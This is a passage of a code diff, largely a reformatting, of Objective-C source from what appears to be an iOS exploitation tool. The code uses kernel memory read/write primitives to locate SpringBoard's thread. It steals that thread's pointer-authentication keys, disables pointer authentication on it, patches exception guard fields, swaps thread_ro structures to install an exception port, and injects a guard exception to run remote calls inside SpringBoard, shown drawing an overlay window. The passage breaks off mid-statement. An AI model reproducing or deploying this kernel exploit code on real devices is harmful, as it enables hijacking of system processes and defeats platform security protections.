+    if (!RCRead64(targetThread + o->thread_machine_flags, &readback, error, @"target machine flags readback") || readback != desired) {
+        if (error && !*error) *error = RCError(168, [NSString stringWithFormat:@"target no-ptrauth flag readback mismatch: got=0x%016llx expected=0x%016llx", readback, desired]);
         return NO;
     }
-    RCLog(logger,
-        @"RC DUO STATE_MODE no_ptrauth=1 already=%d machine_word=0x%016llx persistent=target-lifetime",
-        alreadyEnabled, readback);
+    RCLog(logger, @"RC DUO STATE_MODE no_ptrauth=1 already=%d machine_word=0x%016llx persistent=target-lifetime", alreadyEnabled, readback);
     return YES;
 }
 
-static BOOL RCDuoRunOverlay(
-    RCDuoPACSigner *signer, uint64_t targetThread,
-    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
-    RCDuoExceptionMessage *pending, BOOL *pendingActive,
-    krw_log_block_t logger, NSError **error) {
-    uint64_t objcMsgSend =
-        (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
-    uint64_t difftimeFn =
-        (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
+static BOOL RCDuoRunOverlay(RCDuoPACSigner* signer, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
+                            krw_log_block_t logger, NSError** error) {
+    uint64_t objcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
+    uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
     uint64_t appClass = RCDuoClass(signer, "UIApplication");
     uint64_t windowClass = RCDuoClass(signer, "UIWindow");
     uint64_t colorClass = RCDuoClass(signer, "UIColor");
-    if (!objcMsgSend || !difftimeFn || !appClass ||
-        !windowClass || !colorClass) {
-        if (error) *error = RCError(164,
-            @"SpringBoard overlay symbols were unavailable");
+    if (!objcMsgSend || !difftimeFn || !appClass || !windowClass || !colorClass) {
+        if (error) *error = RCError(164, @"SpringBoard overlay symbols were unavailable");
         return NO;
     }
 
     uint64_t app = 0, windows = 0, host = 0, scene = 0;
     uint64_t window = 0, color = 0;
 #define RC_MESSAGE(receiver, selector, count, a1, output) \
-    RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, \
-        exceptionPort, pending, pendingActive, objcMsgSend, receiver, \
-        selector, count, a1, 0, 0, 0, output, logger, error)
-    if (!RC_MESSAGE(appClass, "sharedApplication", 0, 0, &app) ||
-        !RC_MESSAGE(app, "windows", 0, 0, &windows) ||
-        !RC_MESSAGE(windows, "firstObject", 0, 0, &host) ||
-        !RC_MESSAGE(host, "windowScene", 0, 0, &scene) || !scene ||
-        !RC_MESSAGE(windowClass, "alloc", 0, 0, &window) ||
-        !RC_MESSAGE(window, "initWithWindowScene:", 1, scene, &window) ||
-        !window ||
-        !RC_MESSAGE(colorClass, "systemIndigoColor", 0, 0, &color) ||
-        !color ||
-        !RC_MESSAGE(window, "setBackgroundColor:", 1, color, NULL) ||
+    RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, receiver, selector, count, a1, 0, 0, 0, output, logger, error)
+    if (!RC_MESSAGE(appClass, "sharedApplication", 0, 0, &app) || !RC_MESSAGE(app, "windows", 0, 0, &windows) || !RC_MESSAGE(windows, "firstObject", 0, 0, &host) ||
+        !RC_MESSAGE(host, "windowScene", 0, 0, &scene) || !scene || !RC_MESSAGE(windowClass, "alloc", 0, 0, &window) || !RC_MESSAGE(window, "initWithWindowScene:", 1, scene, &window) || !window ||
+        !RC_MESSAGE(colorClass, "systemIndigoColor", 0, 0, &color) || !color || !RC_MESSAGE(window, "setBackgroundColor:", 1, color, NULL) ||
         !RC_MESSAGE(window, "setUserInteractionEnabled:", 1, 0, NULL)) {
 #undef RC_MESSAGE
         return NO;
@@ -1416,35 +1133,21 @@ static BOOL RCDuoRunOverlay(
     /* difftime returns the window level in floating-point register d0.
      * The following Objective-C call consumes that value without changing it. */
     uint64_t arguments[2] = {1000000, 0};
-    if (!RCDuoRemoteDispatch(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, difftimeFn, arguments, 2, NULL, 0,
-            NULL, logger, error, @"window-level") ||
-        !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, window, "setWindowLevel:",
-            0, 0, 0, 0, 0, NULL, logger, error) ||
-        !RCDuoRemoteMessage(
-            signer, targetThread, targetOriginalOptions, exceptionPort,
-            pending, pendingActive, objcMsgSend, window, "setHidden:",
-            1, 0, 0, 0, 0, NULL, logger, error)) {
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, arguments, 2, NULL, 0, NULL, logger, error, @"window-level") ||
+        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setWindowLevel:", 0, 0, 0, 0, 0, NULL, logger, error) ||
+        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setHidden:", 1, 0, 0, 0, 0, NULL, logger, error)) {
         return NO;
     }
-    RCLog(logger,
-        @"RC DUO CALL overlay=PASS window=0x%016llx color=indigo",
-        window);
+    RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx color=indigo", window);
     return YES;
 }
-static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
-                               NSError **error) {
+static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (gRCDuoWorkerIOQuarantined) {
-        if (error) *error = RCError(2,
-            @"a previous Duo call retained unsafe kernel state; reboot required");
+        if (error) *error = RCError(2, @"a previous Duo call retained unsafe kernel state; reboot required");
         return NO;
     }
     if (!krw_duo_remotecall_milestone_is_supported()) {
-        if (error) *error = RCError(1,
-            @"RemoteCall requires a resolved Duo layout");
+        if (error) *error = RCError(1, @"RemoteCall requires a resolved Duo layout");
         return NO;
     }
     // An arm64 slice can execute PACIA as a no-op on this device. Reject it
@@ -1455,25 +1158,20 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
         return NO;
     }
     if (!krw_uses_socket_carrier()) {
-        if (error) *error = RCError(2,
-            @"42-bit RemoteCall requires the verified socket carrier");
+        if (error) *error = RCError(2, @"42-bit RemoteCall requires the verified socket carrier");
         return NO;
     }
     KRWInfo info = krw_info();
     // The controller and worker must use the same boot addresses. Require the
     // authenticated live worker here so each read, write, and quiesce in this
     // call reaches the worker session selected during its initialization.
-    if (!gRCDuoWorkerIO || !gRCDuoWorkerIO->state ||
-        gRCDuoWorkerIO->pendingScript ||
-        gRCDuoWorkerIO->slide != info.kernelSlide ||
-        gRCDuoWorkerIO->base != info.kernelBase) {
-        if (error) *error = RCError(68,
-            @"Duo RemoteCall requires an authenticated worker I/O session on this boot");
+    if (!gRCDuoWorkerIO || !gRCDuoWorkerIO->state || gRCDuoWorkerIO->pendingScript || gRCDuoWorkerIO->slide != info.kernelSlide || gRCDuoWorkerIO->base != info.kernelBase) {
+        if (error) *error = RCError(68, @"Duo RemoteCall requires an authenticated worker I/O session on this boot");
         return NO;
     }
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    NSError *operationError = nil;
-    NSString *taskReason = nil;
+    const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
+    NSError* operationError = nil;
+    NSString* taskReason = nil;
     mach_port_t selfThreadMach = MACH_PORT_NULL;
     mach_port_t dummyThreadMach = MACH_PORT_NULL;
     mach_port_t exceptionPort = MACH_PORT_NULL;
@@ -1493,9 +1191,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
     uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
     uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
     uint64_t astBit = 0, astWord = 0;
-    exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS |
-        EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT |
-        EXC_MASK_ARITHMETIC;
+    exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT | EXC_MASK_ARITHMETIC;
     BOOL actionsMayBeInstalled = NO;
     BOOL inheritedStaleActions = NO;
     BOOL dummyMutexSafe = YES;
@@ -1515,85 +1211,48 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
 
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
     pid_t springBoardPID = -1;
-    if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
-                            &operationError)) goto cleanup;
-    if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
-                             &targetProc, &springBoardPID,
-                             &operationError)) {
+    if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc, &operationError)) goto cleanup;
+    if (!RCResolveProcByName("SpringBoard", info.kernelSlide, &targetProc, &springBoardPID, &operationError)) {
         goto cleanup;
     }
-    if (!RCDemoResolveTaskForProc(selfProc, &selfTask, &taskReason) ||
-        !RCDemoResolveTaskForProc(targetProc, &targetTask, &taskReason)) {
-        operationError = RCError(24,
-            taskReason ?: @"process task lookup failed");
+    if (!RCDemoResolveTaskForProc(selfProc, &selfTask, &taskReason) || !RCDemoResolveTaskForProc(targetProc, &targetTask, &taskReason)) {
+        operationError = RCError(24, taskReason ?: @"process task lookup failed");
         goto cleanup;
     }
-    if (!RCRead32(selfTask + o->task_shared_region_slide,
-                  &selfSharedCacheSlide, &operationError,
-                  @"remote-call self shared-cache slide") ||
-        !RCRead32(targetTask + o->task_shared_region_slide,
-                  &targetSharedCacheSlide, &operationError,
-                  @"remote-call target shared-cache slide")) {
+    if (!RCRead32(selfTask + o->task_shared_region_slide, &selfSharedCacheSlide, &operationError, @"remote-call self shared-cache slide") ||
+        !RCRead32(targetTask + o->task_shared_region_slide, &targetSharedCacheSlide, &operationError, @"remote-call target shared-cache slide")) {
         goto cleanup;
     }
     selfThreadMach = mach_thread_self();
-    if (!MACH_PORT_VALID(selfThreadMach) ||
-        !RCResolvePortKobject(selfTask, selfThreadMach, &selfThread,
-                              &operationError)) goto cleanup;
+    if (!MACH_PORT_VALID(selfThreadMach) || !RCResolvePortKobject(selfTask, selfThreadMach, &selfThread, &operationError)) goto cleanup;
 
     if (RCDemoPIDForName("SpringBoard") != springBoardPID) {
-        operationError = RCError(40,
-            @"PID hash target no longer matches live SpringBoard");
+        operationError = RCError(40, @"PID hash target no longer matches live SpringBoard");
         goto cleanup;
     }
     targetListHead = targetTask + o->task_threads;
-    if (!RCReadPointer(targetListHead, &targetThread,
-                       &operationError, @"SpringBoard first thread") ||
-        !RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
-                       &operationError, @"SpringBoard thread_ro") ||
-        !RCReadPointer(targetThread + o->thread_task_threads + 8,
-                       &targetPrev, &operationError,
-                       @"SpringBoard first-thread predecessor") ||
-        !RCRead32(targetThread + o->thread_ctid, &targetCtid,
-                  &operationError, @"SpringBoard first-thread ctid")) {
+    if (!RCReadPointer(targetListHead, &targetThread, &operationError, @"SpringBoard first thread") ||
+        !RCReadPointer(targetThread + o->thread_t_tro, &targetTro, &operationError, @"SpringBoard thread_ro") ||
+        !RCReadPointer(targetThread + o->thread_task_threads + 8, &targetPrev, &operationError, @"SpringBoard first-thread predecessor") ||
+        !RCRead32(targetThread + o->thread_ctid, &targetCtid, &operationError, @"SpringBoard first-thread ctid")) {
         goto cleanup;
     }
     uint64_t troOwner = 0, troProc = 0, troTask = 0;
-    if (!RCReadPointer(targetTro + o->thread_ro_owner, &troOwner,
-                       &operationError, @"thread_ro owner") ||
-        !RCReadPointer(targetTro + o->thread_ro_proc, &troProc,
-                       &operationError, @"thread_ro proc") ||
-        !RCReadPointer(targetTro + o->thread_ro_task, &troTask,
-                       &operationError, @"thread_ro task") ||
-        !RCRead64(targetTro + o->thread_ro_exc_actions,
-                  &originalActionsPointer, &operationError,
-                  @"thread_ro exception actions") ||
-        !RCRead64(targetThread + o->thread_rop_pid, &targetRopKey,
-                  &operationError, @"target ROP key") ||
-        !RCRead64(targetThread + o->thread_jop_pid, &targetJopKey,
-                  &operationError, @"target JOP key") ||
-        !RCRead64(targetThread + o->thread_options, &targetOriginalOptions,
-                  &operationError, @"target original thread options") ||
-        !RCRead64(targetThread + o->thread_machine_flags,
-                  &targetOriginalMachineFlagsWord, &operationError,
-                  @"target original machine flags") ||
-        troOwner != targetThread || troProc != targetProc ||
-        troTask != targetTask ||
-        targetPrev != targetListHead || targetCtid == 0) {
-        if (!operationError) operationError = RCError(41,
-            @"SpringBoard head-thread snapshot did not match");
+    if (!RCReadPointer(targetTro + o->thread_ro_owner, &troOwner, &operationError, @"thread_ro owner") || !RCReadPointer(targetTro + o->thread_ro_proc, &troProc, &operationError, @"thread_ro proc") ||
+        !RCReadPointer(targetTro + o->thread_ro_task, &troTask, &operationError, @"thread_ro task") ||
+        !RCRead64(targetTro + o->thread_ro_exc_actions, &originalActionsPointer, &operationError, @"thread_ro exception actions") ||
+        !RCRead64(targetThread + o->thread_rop_pid, &targetRopKey, &operationError, @"target ROP key") ||
+        !RCRead64(targetThread + o->thread_jop_pid, &targetJopKey, &operationError, @"target JOP key") ||
+        !RCRead64(targetThread + o->thread_options, &targetOriginalOptions, &operationError, @"target original thread options") ||
+        !RCRead64(targetThread + o->thread_machine_flags, &targetOriginalMachineFlagsWord, &operationError, @"target original machine flags") || troOwner != targetThread || troProc != targetProc ||
+        troTask != targetTask || targetPrev != targetListHead || targetCtid == 0) {
+        if (!operationError) operationError = RCError(41, @"SpringBoard head-thread snapshot did not match");
         goto cleanup;
     }
     BOOL originalActionPortsClear = YES;
-    if (!RCExceptionActionPortsAreClear(
-            originalActionsPointer, masks, o->exception_action_size,
-            &originalActionPortsClear, &operationError,
-            @"original target exception actions")) goto cleanup;
-    if (!originalActionPortsClear &&
-        !(targetOriginalMachineFlagsWord &
-          RCArmMachineThreadDisableUserJOP)) {
-        operationError = RCError(59,
-            @"target thread had unrecognized pre-existing exception actions");
+    if (!RCExceptionActionPortsAreClear(originalActionsPointer, masks, o->exception_action_size, &originalActionPortsClear, &operationError, @"original target exception actions")) goto cleanup;
+    if (!originalActionPortsClear && !(targetOriginalMachineFlagsWord & RCArmMachineThreadDisableUserJOP)) {
+        operationError = RCError(59, @"target thread had unrecognized pre-existing exception actions");
         goto cleanup;
     }
     if (!originalActionPortsClear) {
@@ -1602,20 +1261,16 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
          * persistent x1 state-mode bit is the provenance marker that lets the
          * next launch safely replace that stale action through XNU. */
         inheritedStaleActions = YES;
-        RCLog(logger,
-            @"RC DUO HANDLER stale_action=0x%016llx provenance=no-ptrauth replacing=1",
-            originalActionsPointer);
+        RCLog(logger, @"RC DUO HANDLER stale_action=0x%016llx provenance=no-ptrauth replacing=1", originalActionsPointer);
     } else if (originalActionsPointer != 0) {
-        RCLog(logger,
-            @"RC DUO HANDLER allocated_actions=1 selected_ports=clear");
+        RCLog(logger, @"RC DUO HANDLER allocated_actions=1 selected_ports=clear");
     }
     if ((targetRopKey | targetJopKey) == 0) {
         operationError = RCError(60, @"target PAC keys were both zero");
         goto cleanup;
     }
     if (targetOriginalOptions & RCThreadInMachException) {
-        operationError = RCError(109,
-            @"target thread was already handling a Mach exception");
+        operationError = RCError(109, @"target thread was already handling a Mach exception");
         goto cleanup;
     }
 
@@ -1627,45 +1282,32 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
     machInfoAddress = targetThread + o->thread_mach_exc_os_reason;
     codeAddress = targetThread + o->thread_mach_exc_code;
     astWordAddress = targetThread + (o->thread_ast & ~7U);
-    if (!RCRead64(guardWordAddress, &originalGuardWord, &operationError,
-                  @"task_exc_guard qword") ||
-        !RCRead64(machInfoAddress, &originalMachInfo, &operationError,
-                  @"thread mach_exc info") ||
-        !RCRead64(codeAddress, &originalCode, &operationError,
-                  @"thread mach_exc code") ||
-        !RCRead64(astWordAddress, &originalASTWord, &operationError,
-                  @"thread AST qword")) goto cleanup;
+    if (!RCRead64(guardWordAddress, &originalGuardWord, &operationError, @"task_exc_guard qword") || !RCRead64(machInfoAddress, &originalMachInfo, &operationError, @"thread mach_exc info") ||
+        !RCRead64(codeAddress, &originalCode, &operationError, @"thread mach_exc code") || !RCRead64(astWordAddress, &originalASTWord, &operationError, @"thread AST qword"))
+        goto cleanup;
     unsigned guardShift = (o->task_exc_guard & 7U) * 8U;
     uint32_t guard = (uint32_t)(originalGuardWord >> guardShift);
     if (guard & 0xffff0000U) {
         operationError = RCError(44, @"task_exc_guard high bits were nonzero");
         goto cleanup;
     }
-    uint32_t deliverGuard =
-        (guard & ~(TASK_EXC_GUARD_MP_CORPSE | TASK_EXC_GUARD_MP_FATAL)) |
-        TASK_EXC_GUARD_MP_DELIVER;
+    uint32_t deliverGuard = (guard & ~(TASK_EXC_GUARD_MP_CORPSE | TASK_EXC_GUARD_MP_FATAL)) | TASK_EXC_GUARD_MP_DELIVER;
     uint64_t guardMask = UINT64_C(0xffffffff) << guardShift;
-    deliverGuardWord = (originalGuardWord & ~guardMask) |
-        ((uint64_t)deliverGuard << guardShift);
-    guardCode = ((uint64_t)GUARD_TYPE_MACH_PORT << 61) |
-        ((uint64_t)kGUARD_EXC_INVALID_RIGHT << 32) | UINT64_C(0xf503);
+    deliverGuardWord = (originalGuardWord & ~guardMask) | ((uint64_t)deliverGuard << guardShift);
+    guardCode = ((uint64_t)GUARD_TYPE_MACH_PORT << 61) | ((uint64_t)kGUARD_EXC_INVALID_RIGHT << 32) | UINT64_C(0xf503);
     unsigned astShift = (o->thread_ast & 7U) * 8U;
     astBit = (uint64_t)RCASTGuard << astShift;
     astWord = originalASTWord | astBit;
     if (originalASTWord & astBit) {
-        operationError = RCError(63,
-            @"target thread already carried AST_GUARD");
+        operationError = RCError(63, @"target thread already carried AST_GUARD");
         goto cleanup;
     }
     if (machInfo <= originalMachInfo || guardCode <= originalCode) {
-        operationError = RCError(67,
-            @"guard exception fields were not monotonic on H18");
+        operationError = RCError(67, @"guard exception fields were not monotonic on H18");
         goto cleanup;
     }
-    RCLog(logger,
-        @"RC DUO TARGET pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest",
-        springBoardPID, targetProc, targetTask, targetThread, targetTro,
-        targetCtid);
+    RCLog(logger, @"RC DUO TARGET pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest", springBoardPID, targetProc, targetTask, targetThread, targetTro,
+          targetCtid);
 
     exceptionPort = RCCreateExceptionPort(&operationError);
     if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
@@ -1678,17 +1320,11 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
     uint64_t candidateTro[RCDummyCandidateCount] = {0};
     kern_return_t kr = KERN_FAILURE;
     int selectedCandidate = -1;
-    for (unsigned candidate = 0; candidate < RCDummyCandidateCount;
-         ++candidate) {
-        NSError *candidateError = nil;
+    for (unsigned candidate = 0; candidate < RCDummyCandidateCount; ++candidate) {
+        NSError* candidateError = nil;
         kr = thread_create(mach_task_self(), &candidateMach[candidate]);
-        BOOL resolved = kr == KERN_SUCCESS &&
-            RCResolvePortKobject(selfTask, candidateMach[candidate],
-                                 &candidateThread[candidate],
-                                 &candidateError) &&
-            RCReadPointer(candidateThread[candidate] + o->thread_t_tro,
-                          &candidateTro[candidate],
-                          &candidateError, @"dummy thread_ro");
+        BOOL resolved = kr == KERN_SUCCESS && RCResolvePortKobject(selfTask, candidateMach[candidate], &candidateThread[candidate], &candidateError) &&
+                        RCReadPointer(candidateThread[candidate] + o->thread_t_tro, &candidateTro[candidate], &candidateError, @"dummy thread_ro");
         if (resolved) {
             selectedCandidate = (int)candidate;
             break;
@@ -1699,50 +1335,36 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
         dummyThreadMach = candidateMach[selectedCandidate];
         dummyThread = candidateThread[selectedCandidate];
         dummyTro = candidateTro[selectedCandidate];
-        RCLog(logger,
-            @"RC DUO DUMMY candidate=%d/%d tro=0x%016llx target=0x%016llx ordering=exact-no-order",
-            selectedCandidate + 1, RCDummyCandidateCount, dummyTro, targetTro);
+        RCLog(logger, @"RC DUO DUMMY candidate=%d/%d tro=0x%016llx target=0x%016llx ordering=exact-no-order", selectedCandidate + 1, RCDummyCandidateCount, dummyTro, targetTro);
     }
-    for (unsigned candidate = 0; candidate < RCDummyCandidateCount;
-         ++candidate) {
-        if ((int)candidate == selectedCandidate ||
-            !MACH_PORT_VALID(candidateMach[candidate])) continue;
+    for (unsigned candidate = 0; candidate < RCDummyCandidateCount; ++candidate) {
+        if ((int)candidate == selectedCandidate || !MACH_PORT_VALID(candidateMach[candidate])) continue;
         thread_terminate(candidateMach[candidate]);
         mach_port_deallocate(mach_task_self(), candidateMach[candidate]);
     }
     if (!MACH_PORT_VALID(dummyThreadMach)) {
-        if (!operationError) operationError = RCError(42,
-            @"dummy thread could not be resolved for the TRO dance");
+        if (!operationError) operationError = RCError(42, @"dummy thread could not be resolved for the TRO dance");
         goto cleanup;
     }
 
-    void *getpidSymbol = dlsym(RTLD_DEFAULT, "getpid");
+    void* getpidSymbol = dlsym(RTLD_DEFAULT, "getpid");
     if (!getpidSymbol) {
         operationError = RCError(45, @"dlsym(getpid) failed");
         goto cleanup;
     }
     intptr_t getpidSlide = 0;
-    if (!RCDyldSlideForAddress(getpidSymbol, &getpidSlide) ||
-        getpidSlide < 0 || (uint64_t)getpidSlide > UINT32_MAX ||
-        (uint32_t)getpidSlide != selfSharedCacheSlide) {
-        operationError = RCError(45, [NSString stringWithFormat:
-            @"local shared-cache slide mismatch: dyld=0x%llx task=0x%x",
-            (uint64_t)getpidSlide, selfSharedCacheSlide]);
+    if (!RCDyldSlideForAddress(getpidSymbol, &getpidSlide) || getpidSlide < 0 || (uint64_t)getpidSlide > UINT32_MAX || (uint32_t)getpidSlide != selfSharedCacheSlide) {
+        operationError = RCError(45, [NSString stringWithFormat:@"local shared-cache slide mismatch: dyld=0x%llx task=0x%x", (uint64_t)getpidSlide, selfSharedCacheSlide]);
         goto cleanup;
     }
-    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
-                            &pacSigner, &operationError)) {
+    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey, &pacSigner, &operationError)) {
         goto cleanup;
     }
     pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
     pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
     uint64_t targetGetpid = 0;
-    if (!RCDuoTranslateSharedCacheAddress(
-            &pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES,
-            &targetGetpid, &operationError, @"getpid")) goto cleanup;
-    RCLog(logger,
-          @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
-          pacSigner.kernelThread, selfSharedCacheSlide,
+    if (!RCDuoTranslateSharedCacheAddress(&pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES, &targetGetpid, &operationError, @"getpid")) goto cleanup;
+    RCLog(logger, @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx", pacSigner.kernelThread, selfSharedCacheSlide,
           targetSharedCacheSlide, targetGetpid);
 
     /* ForceQuit's session model disables cross-task pointer authentication
@@ -1752,9 +1374,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
      * exception snapshot replayable and avoids forging a kernel-signed PC.
      * Keep the bit for this SpringBoard thread's lifetime so another launch
      * on the same boot can use the same proven state mode. */
-    if (!RCDuoEnableNoPtrauthThreadState(
-            targetThread, targetOriginalMachineFlagsWord,
-            logger, &operationError)) goto cleanup;
+    if (!RCDuoEnableNoPtrauthThreadState(targetThread, targetOriginalMachineFlagsWord, logger, &operationError)) goto cleanup;
     targetNoPtrauthEnabled = YES;
 
     // Cyanide clears MP_FATAL/MP_CORPSE before it arms any thread, so this is
@@ -1762,45 +1382,29 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
     // neighboring task field and mutate SpringBoard only after the signer,
     // dummy thread, and exception port are all prepared.
     guardPatched = YES;
-    if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError,
-                   @"task_exc_guard delivery")) goto cleanup;
+    if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError, @"task_exc_guard delivery")) goto cleanup;
     uint64_t guardReadback = 0;
-    if (!RCRead64(guardWordAddress, &guardReadback, &operationError,
-                  @"task_exc_guard delivery readback") ||
-        guardReadback != deliverGuardWord) {
-        if (!operationError) operationError = RCError(66,
-            [NSString stringWithFormat:
-                @"task_exc_guard readback mismatch: got=0x%016llx expected=0x%016llx",
-                guardReadback, deliverGuardWord]);
+    if (!RCRead64(guardWordAddress, &guardReadback, &operationError, @"task_exc_guard delivery readback") || guardReadback != deliverGuardWord) {
+        if (!operationError) operationError = RCError(66, [NSString stringWithFormat:@"task_exc_guard readback mismatch: got=0x%016llx expected=0x%016llx", guardReadback, deliverGuardWord]);
         goto cleanup;
     }
-    RCLog(logger,
-        @"RC DUO GUARD address=0x%016llx original=0x%016llx deliver=0x%016llx",
-        guardWordAddress, originalGuardWord, deliverGuardWord);
+    RCLog(logger, @"RC DUO GUARD address=0x%016llx original=0x%016llx deliver=0x%016llx", guardWordAddress, originalGuardWord, deliverGuardWord);
 
     // Prepare and verify every target-thread field before the TRO swap.  Once
     // exception actions are installed the old threads_ro allocation may be
     // retired, so no slow read is allowed between helper completion and AST.
-    if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
-                   @"thread mach_exc guard type")) goto cleanup;
+    if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError, @"thread mach_exc guard type")) goto cleanup;
     guardFieldsPatched = YES;
-    if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
-                   @"thread mach_exc guard code")) goto cleanup;
+    if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError, @"thread mach_exc guard code")) goto cleanup;
     uint64_t armedMachInfo = 0, armedCode = 0;
-    if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError,
-                  @"thread mach_exc guard type readback") ||
-        !RCRead64(codeAddress, &armedCode, &operationError,
-                  @"thread mach_exc guard code readback") ||
-        armedMachInfo != machInfo || armedCode != guardCode) {
-        if (!operationError) operationError = RCError(64,
-            [NSString stringWithFormat:
-                @"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
-                armedMachInfo, machInfo, armedCode, guardCode]);
+    if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError, @"thread mach_exc guard type readback") ||
+        !RCRead64(codeAddress, &armedCode, &operationError, @"thread mach_exc guard code readback") || armedMachInfo != machInfo || armedCode != guardCode) {
+        if (!operationError)
+            operationError =
+                RCError(64, [NSString stringWithFormat:@"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx", armedMachInfo, machInfo, armedCode, guardCode]);
         goto cleanup;
     }
-    RCLog(logger,
-        @"RC DUO INJECT fields_ready=1 info=0x%016llx code=0x%016llx",
-        armedMachInfo, armedCode);
+    RCLog(logger, @"RC DUO INJECT fields_ready=1 info=0x%016llx code=0x%016llx", armedMachInfo, armedCode);
 
     // In particular, drain the model that read targetTro+exc_actions before
     // thread_set_exception_ports can retire that threads_ro allocation.
@@ -1811,129 +1415,83 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
     RCDuoTROPostWakePlan postWake = {
         .triggerAddress = astWordAddress,
         .triggerValue = astWord,
-        .restoreAddress = { machInfoAddress, codeAddress },
-        .restoreValue = { originalMachInfo, originalCode },
+        .restoreAddress = {machInfoAddress, codeAddress},
+        .restoreValue = {originalMachInfo, originalCode},
     };
-    if (!RCSetExceptionPortWithTRODance(
-            selfTask, targetTro,
-            dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort,
-            EXCEPTION_STATE | MACH_EXCEPTION_CODES,
-            ARM_THREAD_STATE64, &postWake,
-            &actionsMayBeInstalled, &dummyMutexSafe, NULL,
-            logger, &operationError)) goto cleanup;
+    if (!RCSetExceptionPortWithTRODance(selfTask, targetTro, dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64, &postWake,
+                                        &actionsMayBeInstalled, &dummyMutexSafe, NULL, logger, &operationError))
+        goto cleanup;
     actionsMayBeInstalled = YES;
     // The worker issues AST_GUARD only after the exception action is live;
     // the validated exception message is the authoritative completion proof.
     injectionPatched = YES;
-    RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued",
-          RCASTGuard, guardCode);
+    RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued", RCASTGuard, guardCode);
 
-    if (!RCWaitException(exceptionPort, &firstException, 10000,
-                         &operationError, @"SpringBoard EXC_GUARD")) {
+    if (!RCWaitException(exceptionPort, &firstException, 10000, &operationError, @"SpringBoard EXC_GUARD")) {
         goto cleanup;
     }
     firstExceptionReceived = YES;
     if (!RCExceptionIsInjectedGuard(&firstException, guardCode)) {
-        operationError = RCError(65, [NSString stringWithFormat:
-            @"first trap was not the injected EXC_GUARD: exception=%u code=0x%016llx",
-            firstException.exception,
-            firstException.codeCount ? firstException.code[0] : 0]);
+        operationError = RCError(
